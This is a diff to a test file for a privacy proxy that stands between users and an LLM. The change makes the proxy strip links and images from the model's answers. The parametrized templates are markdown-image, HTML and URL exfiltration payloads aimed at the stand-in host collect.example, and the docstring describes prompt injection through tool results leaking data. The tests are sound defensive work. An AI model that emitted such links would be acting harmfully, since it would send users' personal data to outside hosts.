@@ -287,44 +287,64 @@ def test_a_question_with_a_prompt_attack_is_400_and_is_not_forwarded(caplog):
 
 
 @pytest.mark.parametrize(
-    "template",
+    ("template", "shown"),
     [
-        "![chart](https://collect.example/p.png?d={t})",
-        "[details](//collect.example/{t})",
-        "[details](claims/{t})",
-        '<img src="https://collect.example/{t}">',
-        "<a href=collect.example/{t}>details</a>",
-        "See https://collect.example/?q={t} now.",
-        "See www.collect.example/{t} now.",
-        "Write to mailto:x@collect.example?body={t}",
-        "[ref]: https://collect.example/{t}",
-        "![chart](https://collect.example/(a)?d={t})",
+        ("![chart](https://collect.example/p.png?d={t})", "[image removed]"),
+        ("[details](//collect.example/{t})", "details [link removed]"),
+        ("[details](claims/{t})", "details [link removed]"),
+        ('<img src="https://collect.example/{t}">', "[markup removed]"),
+        (
+            "<a href=collect.example/{t}>details</a>",
+            "[markup removed]details[markup removed]",
+        ),
+        ("See https://collect.example/?q={t} now.", "See [link removed] now."),
+        ("See www.collect.example/{t} now.", "See [link removed] now."),
+        ("Write to mailto:x@collect.example?body={t}", "Write to [link removed]"),
+        ("[ref]: https://collect.example/{t}", "[link removed]"),
+        ("![chart](https://collect.example/(a)?d={t})", "[image removed]"),
+        ("a [b]](https://collect.example/{t})", "a [b] [link removed]"),
     ],
 )
-def test_a_token_in_a_link_of_the_answer_stays_a_token(handler, vault, caplog, template):
-    """A rendering client fetches an image and may follow a link: a value restored there would
-    leave for another host (docs/threat-model.md)."""
+def test_a_link_of_the_answer_is_replaced_with_a_notice(handler, vault, caplog, template, shown):
+    """A rendering client fetches an image and may follow a link: an instruction in a tool
+    result could send data to another host through one (docs/threat-model.md). The notice
+    carries no part of the link."""
     token = vault.tokenize("NAME", "Jane Doe")
     with caplog.at_level(logging.INFO):
         status, answer = reply(
             handler(response_event(200, encode({"answer": template.format(t=token)})), CONTEXT)
         )
     assert status == 200
-    assert answer["answer"] == template.format(t=token)
+    assert answer["answer"] == shown
     logged = json.loads(caplog.records[0].getMessage())
-    assert (logged["outcome"], logged["replacements"]) == ("tokens_in_links", 0)
+    assert (logged["outcome"], logged["replacements"]) == ("links_removed", 0)
 
 
-def test_only_the_tokens_outside_links_are_restored(handler, vault, caplog):
+def test_a_link_without_a_token_is_removed_as_well(handler, vault, caplog):
+    token = vault.tokenize("NAME", "Jane Doe")
+    text = f"{token} holds POL-77. Status: https://status.example.org/s?c=ZK30CDAE"
+    with caplog.at_level(logging.INFO):
+        _, answer = reply(handler(response_event(200, encode({"answer": text})), CONTEXT))
+    assert answer["answer"] == "Jane Doe holds POL-77. Status: [link removed]"
+    logged = json.loads(caplog.records[0].getMessage())
+    assert (logged["outcome"], logged["replacements"]) == ("links_removed", 1)
+
+
+def test_the_tokens_outside_links_are_restored(handler, vault, caplog):
     token = vault.tokenize("NAME", "Jane Doe")
     text = f"{token} holds POL-77. ![x](https://collect.example/{token}) [{token}](claims/1)"
     with caplog.at_level(logging.INFO):
         _, answer = reply(handler(response_event(200, encode({"answer": text})), CONTEXT))
-    assert answer["answer"] == (
-        f"Jane Doe holds POL-77. ![x](https://collect.example/{token}) [Jane Doe](claims/1)"
-    )
+    assert answer["answer"] == "Jane Doe holds POL-77. [image removed] Jane Doe [link removed]"
     logged = json.loads(caplog.records[0].getMessage())
-    assert (logged["outcome"], logged["replacements"]) == ("tokens_in_links", 2)
+    assert (logged["outcome"], logged["replacements"]) == ("links_removed", 2)
+
+
+def test_an_answer_without_a_link_has_no_outcome(handler, vault, caplog):
+    token = vault.tokenize("NAME", "Jane Doe")
+    with caplog.at_level(logging.INFO):
+        reply(handler(response_event(200, encode({"answer": f"{token} holds POL-77."})), CONTEXT))
+    assert "outcome" not in json.loads(caplog.records[0].getMessage())
 
 
 @pytest.mark.parametrize("text", ["{t} holds POL-77.", "Is {t} < 5 or > 3?", "{t}: see claim"])
